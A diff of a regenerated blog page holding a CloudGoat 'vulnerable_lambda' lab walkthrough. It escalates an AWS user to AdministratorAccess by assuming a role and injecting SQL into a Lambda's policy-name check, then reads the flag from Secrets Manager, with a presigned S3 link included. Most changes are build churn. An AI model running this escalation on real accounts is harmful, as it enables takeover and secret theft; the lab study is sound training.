@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -486,16 +486,16 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Find the scenario&rsquo;s secret. (cg-secret-XXXXXX-XXXXXX)</p>
 <h3 id="solution">Solution</h3>
 <p>Start the scenario</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create vulnerable_lambda
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create vulnerable_lambda
 </span></span></code></pre></div><p>We are provided with Access key and secret access key for the user bilbo. This user has the following inline policy:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-user-policies --user-name cg-bilbo-cgid11ohslcese --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-user-policies --user-name cg-bilbo-cgid11ohslcese --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyNames&#34;</span>: [
 </span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;cg-bilbo-cgid11ohslcese-standard-user-assumer&#34;</span>
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-user-policy --user-name cg-bilbo-cgid11ohslcese --policy-name cg-bilbo-cgid11ohslcese-standard-user-assumer --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-user-policy --user-name cg-bilbo-cgid11ohslcese --policy-name cg-bilbo-cgid11ohslcese-standard-user-assumer --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;cg-bilbo-cgid11ohslcese&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;cg-bilbo-cgid11ohslcese-standard-user-assumer&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyDocument&#34;</span>: {
@@ -522,14 +522,14 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>This user has permission to assume the role <code>cg-lambda-invoker*</code>. Lets take a look at what this role is allowed access to.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cg-lambda-invoker-cgid11ohslcese --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cg-lambda-invoker-cgid11ohslcese --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyNames&#34;</span>: [
 </span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;lambda-invoker&#34;</span>
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-role-policy --role-name cg-lambda-invoker-cgid11ohslcese --policy-name lambda-invoker --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-role-policy --role-name cg-lambda-invoker-cgid11ohslcese --policy-name lambda-invoker --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;RoleName&#34;</span>: <span style="color:#e6db74">&#34;cg-lambda-invoker-cgid11ohslcese&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;lambda-invoker&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyDocument&#34;</span>: {
@@ -561,14 +561,14 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>This role allows a bunch of lambda actions, pointing us towards a lambda function which could be exploited. There also exists another role <code>cgid11ohslcese-policy_applier_lambda1</code> with the following policy attached to it.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cgid11ohslcese-policy_applier_lambda1 --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cgid11ohslcese-policy_applier_lambda1 --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyNames&#34;</span>: [
 </span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;policy_applier_lambda1&#34;</span>
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-role-policy --role-name cgid11ohslcese-policy_applier_lambda1 --policy-name policy_applier_lambda1 --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-role-policy --role-name cgid11ohslcese-policy_applier_lambda1 --policy-name policy_applier_lambda1 --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;RoleName&#34;</span>: <span style="color:#e6db74">&#34;cgid11ohslcese-policy_applier_lambda1&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;policy_applier_lambda1&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyDocument&#34;</span>: {
@@ -593,7 +593,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span></code></pre></div><p>This role can do <a href="https://cloud.hacktricks.wiki/en/pentesting-cloud/aws-security/aws-privilege-escalation/aws-iam-privesc.html#iamattachrolepolicy--stsassumeroleiamcreaterole--iamputuserpolicy--iamputgrouppolicy--iamputrolepolicy" target="_blank">iam:AttachUserPolicy</a> on the bilbo user which means that we can make use of it to attach the Administrator policy to the bilbo user to extract the secret.</p>
 <p>The issue is that we cannot directly assume this role as the user does not have the permission of AssumeRole on this resource, and the trust policy of this role also does not allow it.</p>
 <p>Now we can assume the lambda-invoker role to look at the <a href="https://docs.aws.amazon.com/lambda/latest/dg/welcome.html" target="_blank">lambda</a> functions available.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn arn:aws:iam::1234567890:role/cg-lambda-invoker-cgid11ohslcese --role-session-name bilbo2 --profile bilbo
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn arn:aws:iam::1234567890:role/cg-lambda-invoker-cgid11ohslcese --role-session-name bilbo2 --profile bilbo
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws configure --profile invoker
 </span></span><span style="display:flex;"><span>
@@ -606,8 +606,8 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span><span style="color:#75715e">#     &#34;Arn&#34;: &#34;arn:aws:sts::1234567890:assumed-role/cg-lambda-invoker-cgid11ohslcese/bilbo2&#34;</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># }</span>
 </span></span></code></pre></div><p>Typical <a href="https://cloud.hacktricks.wiki/en/pentesting-cloud/aws-security/aws-privilege-escalation/aws-lambda-privesc.html" target="_blank">lambda privesc vectors</a> do not seem to exist here based on the allowed actions so lets look at the available functions and if there are any bugs there.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws lambda list-functions --profile invoker
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws lambda list-functions --profile invoker
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;Functions&#34;</span>: [
 </span></span><span style="display:flex;"><span>        {
 </span></span><span style="display:flex;"><span>            <span style="color:#f92672">&#34;FunctionName&#34;</span>: <span style="color:#e6db74">&#34;cgid11ohslcese-policy_applier_lambda1&#34;</span>,
@@ -623,8 +623,8 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>        }
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws lambda get-function --function-name cgid11ohslcese-policy_applier_lambda1 --profile invoker
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws lambda get-function --function-name cgid11ohslcese-policy_applier_lambda1 --profile invoker
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;Configuration&#34;</span>: {
 </span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;FunctionName&#34;</span>: <span style="color:#e6db74">&#34;cgid11ohslcese-policy_applier_lambda1&#34;</span>,
 </span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;FunctionArn&#34;</span>: <span style="color:#e6db74">&#34;arn:aws:lambda:us-east-1:1234567890:function:cgid11ohslcese-policy_applier_lambda1&#34;</span>,
@@ -645,11 +645,11 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>This gives us the download link for the lambda function.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget <span style="color:#e6db74">&#34;https://prod-04-2014-tasks.s3.us-east-1.amazonaws.com/snapshots/1234567890/cgid11ohslcese-policy_applier_lambda1-91c7d184-f1ef-492c-883f-d0256b39128c?versionId=gG3IUtMrRvQd0V8o8aigMdIWovvSFfhk&amp;X-Amz-Security-Token=IQoJb3JpZ2luX2VjEOz%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLWVhc3QtMSJHMEUCIQDjDwp7T8LWyB6chKJRI%2FirUnYwZdDczEn0R1mteKKNbAIgLTLcvTsY7PoPeKy9dM9zrvC4FBZkJmYOcWS7Lp9MyfcqkgII5f%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FARAAGgw3NDk2Nzg5MDI4MzkiDOfUdJDlhIYHfmHQxSrmATcgEOgxch2Gmwr0QZvtfjLjR2tmqULPhmwAa8FN6oQXdyjvR4rjUzFMBXCzMCZvVe3U4UdFpmro90nvAfKNMcDylG5nccQ1HE81ojQ45nvvPK5MKJGSWme3BIYomswVeS6e6oaaFEIVkNBgKzXW2k%2F%2B50ImtR%2FAGmzXclEuKX3oFb5npUilFFczvw1HSoQ%2BpZdkIlaNbJ5c8KMTCpYYQVEl%2BRfQ%2BlAz3E8xcTMw16ObcdPFniP7L%2B%2BH5qbOjb5zmpWWo1zOzL7yLdY5qqsXIQg5oic500SXBmW5ZjlqgV%2Bagy1XlUFQMJ%2FeksMGOo8Bv86U56owrx0iVT%2FS%2BcVrpiS6xdSHvcRSgCzF2ixsT5G2NkrSyHki76C0R6myP5r6Dpfn0gQHsqf%2BWJooSUVCt2jbH0QDXXkz9GNHvPmekg7gPbAIcAGxjuBEq6pp%2BtEsaMcQ02mPqlMqWY5HBNbo3XFa80pXg7wDWVY1ACFfaSkZQmtQknuAfVWCRUHuj9A%3D&amp;X-Amz-Algorithm=AWS4-HMAC-SHA256&amp;X-Amz-Date=20250702T141400Z&amp;X-Amz-SignedHeaders=host&amp;X-Amz-Expires=599&amp;X-Amz-Credential=ASIA25DCYHY3YRKAMU36%2F20250702%2Fus-east-1%2Fs3%2Faws4_request&amp;X-Amz-Signature=e2309959c4b09c1dd84d95d77f4412b8b3122c7053f37e45747a286b4938a906&#34;</span> -O lambda_function.zip
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget <span style="color:#e6db74">&#34;https://prod-04-2014-tasks.s3.us-east-1.amazonaws.com/snapshots/1234567890/cgid11ohslcese-policy_applier_lambda1-91c7d184-f1ef-492c-883f-d0256b39128c?versionId=gG3IUtMrRvQd0V8o8aigMdIWovvSFfhk&amp;X-Amz-Security-Token=IQoJb3JpZ2luX2VjEOz%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLWVhc3QtMSJHMEUCIQDjDwp7T8LWyB6chKJRI%2FirUnYwZdDczEn0R1mteKKNbAIgLTLcvTsY7PoPeKy9dM9zrvC4FBZkJmYOcWS7Lp9MyfcqkgII5f%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FARAAGgw3NDk2Nzg5MDI4MzkiDOfUdJDlhIYHfmHQxSrmATcgEOgxch2Gmwr0QZvtfjLjR2tmqULPhmwAa8FN6oQXdyjvR4rjUzFMBXCzMCZvVe3U4UdFpmro90nvAfKNMcDylG5nccQ1HE81ojQ45nvvPK5MKJGSWme3BIYomswVeS6e6oaaFEIVkNBgKzXW2k%2F%2B50ImtR%2FAGmzXclEuKX3oFb5npUilFFczvw1HSoQ%2BpZdkIlaNbJ5c8KMTCpYYQVEl%2BRfQ%2BlAz3E8xcTMw16ObcdPFniP7L%2B%2BH5qbOjb5zmpWWo1zOzL7yLdY5qqsXIQg5oic500SXBmW5ZjlqgV%2Bagy1XlUFQMJ%2FeksMGOo8Bv86U56owrx0iVT%2FS%2BcVrpiS6xdSHvcRSgCzF2ixsT5G2NkrSyHki76C0R6myP5r6Dpfn0gQHsqf%2BWJooSUVCt2jbH0QDXXkz9GNHvPmekg7gPbAIcAGxjuBEq6pp%2BtEsaMcQ02mPqlMqWY5HBNbo3XFa80pXg7wDWVY1ACFfaSkZQmtQknuAfVWCRUHuj9A%3D&amp;X-Amz-Algorithm=AWS4-HMAC-SHA256&amp;X-Amz-Date=20250702T141400Z&amp;X-Amz-SignedHeaders=host&amp;X-Amz-Expires=599&amp;X-Amz-Credential=ASIA25DCYHY3YRKAMU36%2F20250702%2Fus-east-1%2Fs3%2Faws4_request&amp;X-Amz-Signature=e2309959c4b09c1dd84d95d77f4412b8b3122c7053f37e45747a286b4938a906&#34;</span> -O lambda_function.zip
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>unzip lambda_function.zip
 </span></span></code></pre></div><p>Within the zip file we can see a few files among which is main.py:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#75715e"># cat main.py</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#75715e"># cat main.py</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> boto3
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> sqlite_utils <span style="color:#f92672">import</span> Database
 </span></span><span style="display:flex;"><span>
@@ -704,9 +704,9 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>    print(handler(payload, <span style="color:#e6db74">&#39;uselessinfo&#39;</span>))
 </span></span></code></pre></div><p>We can see in the lambda function configuration that the &ldquo;Handler&rdquo; is set to &ldquo;main.handler&rdquo; which means that the handler function given above is what is called when lambda function is invoked. The handler function takes 2 arguments, event(which is our payload containing policy_names and user_name) and context, and applies the policies as per a condition. It checks against a database whether the given policy is public or not and based on that it is applied.
-<img src="image.png" alt="database values">
+<img src="/posts/cloud-security-9/image.png" alt="database values">
 In the database it can be seen that the <code>AdministratorAccess</code> policy is not public and hence the function does not allow to apply that policy. We can check by invoking the policy using the <a href="https://docs.aws.amazon.com/cli/latest/reference/lambda/invoke.html" target="_blank">invoke</a> api.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws lambda invoke --function-name cgid11ohslcese-policy_applier_lambda1 --payload <span style="color:#e6db74">&#39;{&#34;policy_names&#34;:[&#34;AdministratorAccess&#34;],&#34;user_name&#34;:&#34;cg-bilbo-cgid11ohslcese&#34;}&#39;</span> test.out --profile invoker
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws lambda invoke --function-name cgid11ohslcese-policy_applier_lambda1 --payload <span style="color:#e6db74">&#39;{&#34;policy_names&#34;:[&#34;AdministratorAccess&#34;],&#34;user_name&#34;:&#34;cg-bilbo-cgid11ohslcese&#34;}&#39;</span> test.out --profile invoker
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># {</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">#     &#34;StatusCode&#34;: 200,</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">#     &#34;ExecutedVersion&#34;: &#34;$LATEST&#34;</span>
@@ -714,9 +714,9 @@ In the database it can be seen that the <code>AdministratorAccess</code> policy 
 </span></span><span style="display:flex;"><span>cat test.out
 </span></span><span style="display:flex;"><span><span style="color:#e6db74">&#34;AdministratorAccess is not an approved policy, please only choose from approved policies and don&#39;t cheat. :) &#34;</span>
 </span></span></code></pre></div><p>We can exploit this check since the policy name is not sanitized and directly passed into the sql query.
-<img src="image-1.png" alt="sql injection">
+<img src="/posts/cloud-security-9/image-1.png" alt="sql injection">
 The first query does not return anything but the second query comments out the <code>public = True</code> check and hence returns the policy name. We can use this same exploit to invoke the lambda function.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws lambda invoke --function-name cgid11ohslcese-policy_applier_lambda1 --payload <span style="color:#e6db74">&#39;{&#34;policy_names&#34;:[&#34;AdministratorAccess&#39;</span><span style="color:#ae81ff">\&#39;</span><span style="color:#e6db74">&#39; --&#34;],&#34;user_name&#34;:&#34;cg-bilbo-cgid11ohslcese&#34;}&#39;</span> test.out --profile invoker
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws lambda invoke --function-name cgid11ohslcese-policy_applier_lambda1 --payload <span style="color:#e6db74">&#39;{&#34;policy_names&#34;:[&#34;AdministratorAccess&#39;</span><span style="color:#ae81ff">\&#39;</span><span style="color:#e6db74">&#39; --&#34;],&#34;user_name&#34;:&#34;cg-bilbo-cgid11ohslcese&#34;}&#39;</span> test.out --profile invoker
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;StatusCode&#34;</span>: 200,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;ExecutedVersion&#34;</span>: <span style="color:#e6db74">&#34;</span>$LATEST<span style="color:#e6db74">&#34;</span>
@@ -724,10 +724,10 @@ The first query does not return anything but the second query comments out the <
 </span></span><span style="display:flex;"><span>cat test.out
 </span></span><span style="display:flex;"><span><span style="color:#e6db74">&#34;All managed policies were applied as expected.&#34;</span>
 </span></span></code></pre></div><p>Now if we check the attached user-policies we can see that bilbo has AdministratorAccess.
-<img src="image-2.png" alt="bilbo is admin now"></p>
+<img src="/posts/cloud-security-9/image-2.png" alt="bilbo is admin now"></p>
 <p>With the bilbo user we are now able to access the secrets manager and extract the secret which is the goal of this scenario.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws secretsmanager list-secrets --profile bilbo --region us-east-1
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws secretsmanager list-secrets --profile bilbo --region us-east-1
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;SecretList&#34;</span>: [
 </span></span><span style="display:flex;"><span>        {
 </span></span><span style="display:flex;"><span>            <span style="color:#f92672">&#34;ARN&#34;</span>: <span style="color:#e6db74">&#34;arn:aws:secretsmanager:us-east-1:1234567890:secret:cgid11ohslcese-final_flag-Rac4eR&#34;</span>,
@@ -757,8 +757,8 @@ The first query does not return anything but the second query comments out the <
 </span></span><span style="display:flex;"><span>        }
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws secretsmanager get-secret-value --secret-id cgid11ohslcese-final_flag --region us-east-1 --profile bilbo
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws secretsmanager get-secret-value --secret-id cgid11ohslcese-final_flag --region us-east-1 --profile bilbo
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;ARN&#34;</span>: <span style="color:#e6db74">&#34;arn:aws:secretsmanager:us-east-1:1234567890:secret:cgid11ohslcese-final_flag-Rac4eR&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;Name&#34;</span>: <span style="color:#e6db74">&#34;cgid11ohslcese-final_flag&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;VersionId&#34;</span>: <span style="color:#e6db74">&#34;terraform-20250702133136388100000002&#34;</span>,
@@ -769,7 +769,7 @@ The first query does not return anything but the second query comments out the <
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;CreatedDate&#34;</span>: <span style="color:#ae81ff">1751463096.926</span>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>Stop the scenario</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy vulnerable_lambda
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy vulnerable_lambda
 </span></span></code></pre></div>
   
   
